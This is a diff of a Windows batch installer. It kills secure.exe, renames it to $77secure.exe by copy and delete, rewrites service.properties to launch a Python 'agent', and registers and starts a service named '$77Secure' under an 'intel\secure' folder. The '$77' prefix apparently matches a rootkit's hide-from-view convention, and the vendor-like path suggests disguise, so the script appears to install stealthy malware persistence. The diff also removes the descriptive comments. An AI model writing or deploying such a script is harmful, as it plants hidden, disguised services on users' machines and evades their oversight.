@@ -14,7 +14,7 @@ if errorlevel 1 (
 )
 
 rem ================================================================
-rem  Configuration — everything lives under intel\secure
+rem  Configuration
 rem ================================================================
 set "LOG=%TEMP%\secure_launch.log"
 echo ==== %DATE% %TIME% ==== > "%LOG%"
@@ -44,13 +44,13 @@ if not exist "%WORKDIR%" (
 echo [%TIME%] Base directory present. >> "%LOG%"
 
 rem ================================================================
-rem  Step 2 - Stop old "Secure" and existing "$77Secure"
+rem  Step 2 - Stop services
 rem ================================================================
 call :StopService "%OLD_SVC_NAME%" 15
 call :StopService "%SVC_NAME%"     15
 
 rem ================================================================
-rem  Step 3 - Kill any running secure.exe / $77secure.exe
+rem  Step 3 - Kill processes
 rem ================================================================
 echo [%TIME%] Killing running secure.exe processes... >> "%LOG%"
 taskkill /F /IM "secure.exe"    >> "%LOG%" 2>&1
@@ -59,10 +59,10 @@ ping -n 2 127.0.0.1 >nul
 echo [%TIME%] Process kill done. >> "%LOG%"
 
 rem ================================================================
-rem  Step 4 - Rename secure.exe -> $77secure.exe (in place)
+rem  Step 4 - Copy secure.exe -> $77secure.exe (copy + delete)
 rem ================================================================
-call :RenameBinary "%WORKDIR%\secure.exe"
-call :RenameBinary "%RUNTIME_DIR%\secure.exe"
+call :CopyAndDeleteBinary "%WORKDIR%\secure.exe"
+call :CopyAndDeleteBinary "%RUNTIME_DIR%\secure.exe"
 
 rem ================================================================
 rem  Step 5 - Verify $77secure.exe exists
@@ -76,13 +76,13 @@ if not exist "%BIN_EXE%" (
 echo [%TIME%] Verified binary exists: "%BIN_EXE%" >> "%LOG%"
 
 rem ================================================================
-rem  Step 6 - Delete old "Secure" and existing "$77Secure" services
+rem  Step 6 - Delete old and existing services
 rem ================================================================
 call :DeleteService "%OLD_SVC_NAME%" 15
 call :DeleteService "%SVC_NAME%"     15
 
 rem ================================================================
-rem  Step 7 - Update service.properties in place
+rem  Step 7 - Update service.properties with $77secure everywhere
 rem ================================================================
 echo [%TIME%] Updating service.properties... >> "%LOG%"
 if exist "%PROP_FILE%" (
@@ -92,12 +92,20 @@ if exist "%PROP_FILE%" (
     >> "%PROP_FILE%" echo pythonPath=C:\Program Files\intel\secure\runtime\$77secure.exe
     >> "%PROP_FILE%" echo parameters=-S -m agent -filelog
     echo [%TIME%] service.properties updated. >> "%LOG%"
+    echo [%TIME%] --- new service.properties content: --- >> "%LOG%"
+    type "%PROP_FILE%" >> "%LOG%"
 ) else (
-    echo [%TIME%] WARNING: "%PROP_FILE%" not found. >> "%LOG%"
+    echo [%TIME%] WARNING: "%PROP_FILE%" not found, creating it. >> "%LOG%"
+    >  "%PROP_FILE%" echo serviceName=$77Secure
+    >> "%PROP_FILE%" echo iconPath=
+    >> "%PROP_FILE%" echo pythonHome=runtime
+    >> "%PROP_FILE%" echo pythonPath=C:\Program Files\intel\secure\runtime\$77secure.exe
+    >> "%PROP_FILE%" echo parameters=-S -m agent -filelog
+    echo [%TIME%] service.properties created. >> "%LOG%"
 )
 
 rem ================================================================
-rem  Step 8 - Create new "$77Secure" service
+rem  Step 8 - Create service
 rem ================================================================
 echo [%TIME%] Creating service "%SVC_NAME%"... >> "%LOG%"
 
@@ -116,7 +124,7 @@ if not "%RC%"=="0" (
 echo [%TIME%] Service created. >> "%LOG%"
 
 rem ================================================================
-rem  Step 9 - Start the "$77Secure" service (last step)
+rem  Step 9 - Start service
 rem ================================================================
 echo [%TIME%] Starting service "%SVC_NAME%"... >> "%LOG%"
 sc start "%SVC_NAME%" >> "%LOG%" 2>&1
@@ -137,44 +145,46 @@ echo [%TIME%] Execution complete. >> "%LOG%"
 exit /b 0
 
 rem ================================================================
-rem  Subroutine: RenameBinary  (idempotent, verifies result)
+rem  Subroutine: CopyAndDeleteBinary  (replaces ren entirely)
 rem ================================================================
-:RenameBinary
+:CopyAndDeleteBinary
 set "SRCFILE=%~1"
 if "%SRCFILE%"=="" goto :eof
 set "DESTFILE=%~dp1$77secure.exe"
 
 if exist "%DESTFILE%" (
-    echo [%TIME%] REN: "%DESTFILE%" already exists - skipping. >> "%LOG%"
+    echo [%TIME%] RENAME: "%DESTFILE%" already exists - skipping copy. >> "%LOG%"
     goto :eof
 )
 if not exist "%SRCFILE%" (
-    echo [%TIME%] REN: "%SRCFILE%" not found - nothing to rename. >> "%LOG%"
+    echo [%TIME%] RENAME: "%SRCFILE%" not found - nothing to do. >> "%LOG%"
     goto :eof
 )
 
+rem Log source attributes
+attrib "%SRCFILE%" >> "%LOG%" 2>&1
 attrib -R -S -H "%SRCFILE%" >> "%LOG%" 2>&1
-ren "%SRCFILE%" "$77secure.exe" >> "%LOG%" 2>&1
-set "RC=%ERRORLEVEL%"
 
-if "%RC%"=="0" (
-    if exist "%DESTFILE%" (
-        echo [%TIME%] REN: "%SRCFILE%" -^> $77secure.exe OK (verified) >> "%LOG%"
-    ) else (
-        echo [%TIME%] REN: reported OK but destination missing! >> "%LOG%"
-    )
+rem Copy content to new name
+echo [%TIME%] RENAME: copying "%SRCFILE%" -^> "$77secure.exe"... >> "%LOG%"
+copy /Y /B "%SRCFILE%" "%DESTFILE%" >> "%LOG%" 2>&1
+if errorlevel 1 (
+    echo [%TIME%] RENAME: COPY failed for "%SRCFILE%" >> "%LOG%"
     goto :eof
 )
 
-echo [%TIME%] REN: first attempt failed rc=%RC%, retrying with ownership reset... >> "%LOG%"
-takeown /F "%SRCFILE%" /A >> "%LOG%" 2>&1
-icacls "%SRCFILE%" /grant *S-1-5-32-544:F >> "%LOG%" 2>&1
-ren "%SRCFILE%" "$77secure.exe" >> "%LOG%" 2>&1
-set "RC2=%ERRORLEVEL%"
-if "!RC2!"=="0" (
-    echo [%TIME%] REN: retry OK. >> "%LOG%"
+if not exist "%DESTFILE%" (
+    echo [%TIME%] RENAME: copy returned 0 but "%DESTFILE%" missing! >> "%LOG%"
+    goto :eof
+)
+
+rem Delete old file
+echo [%TIME%] RENAME: deleting old "%SRCFILE%"... >> "%LOG%"
+del /F /Q "%SRCFILE%" >> "%LOG%" 2>&1
+if exist "%SRCFILE%" (
+    echo [%TIME%] RENAME: WARNING: could not delete "%SRCFILE%" >> "%LOG%"
 ) else (
-    echo [%TIME%] REN: retry FAILED rc=!RC2! >> "%LOG%"
+    echo [%TIME%] RENAME: "%SRCFILE%" -^> $77secure.exe OK (copy+delete) >> "%LOG%"
 )
 goto :eof
 
